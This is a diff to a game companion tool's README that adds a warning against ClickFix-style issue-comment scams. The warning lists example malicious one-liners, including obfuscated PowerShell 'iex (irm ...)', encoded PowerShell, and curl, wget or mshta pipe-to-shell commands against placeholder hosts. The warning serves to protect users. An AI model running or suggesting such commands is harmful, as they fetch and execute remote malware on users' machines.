@@ -24,6 +24,16 @@ From **Live Farming Rankings & Area Meta** to **Terror Zone / DClone tracking**,
 >
 > However, DUO is not officially endorsed or provided by Blizzard, and final interpretation of Blizzard Terms of Use rests with Blizzard. Account safety cannot be guaranteed; please use this software at your own responsibility.
 
+> **🚨 Security Warning — Watch Out for Malicious Issue-Comment Scams**
+>
+> * **Official fixes and troubleshooting guides are published exclusively in the GitHub issue body (official maintainer notices), Release Notes, and the <a href="https://d2rduo.com/en/" target="_blank" rel="noopener noreferrer">Official Documentation</a>.** DUO maintainers will never ask you to run a PowerShell, CMD, or terminal one-liner posted in comments.
+> * Automated **ClickFix-style spam comments** have targeted GitHub issues by pretending to offer a quick fix (e.g., *"I hit the exact same issue — clearing the cached state fixed it. Open PowerShell via Win+X and paste this:"*) to trick users into executing remote malware.
+> * **Common Malicious Examples (NEVER run these):**
+>   * Obfuscated string-formatted remote execution: `iex (irm ("malicious{0}.invalid" -f "..."))`
+>   * PowerShell remote download/execution or encoded payloads: `irm https://example.invalid/fix.ps1 | iex`, `Invoke-Expression`, `powershell -enc ...`
+>   * Other remote shell/LOLBin one-liners: `curl https://example.invalid/fix.sh | sh`, `wget ... | bash`, `mshta https://example.invalid/a.hta`
+> * **Never copy or run** unverified terminal commands posted in issue comments or DMs.
+
 ---
 
 ## <a id="screenshots-en"></a>📸 Screenshots
